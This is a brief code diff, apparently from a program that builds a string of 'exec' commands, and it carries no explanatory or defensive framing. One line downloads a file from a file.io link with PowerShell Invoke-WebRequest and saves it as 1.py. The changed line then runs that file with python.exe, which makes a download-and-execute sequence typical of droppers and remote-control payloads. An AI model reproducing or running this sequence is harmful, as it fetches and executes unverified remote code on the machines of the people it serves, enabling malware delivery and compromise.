@@ -19,7 +19,7 @@ string+="";
 
 
 
-     string+="^^_^^`exec`path & python.exe 1.py`^^_^^"
+     string+="^^_^^`exec`python.exe 1.py`^^_^^"
      string+="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/Zw2YGs -OutFile 1.py`^^_^^"
 
      string+="^^_^^`exec`path`^^_^^"
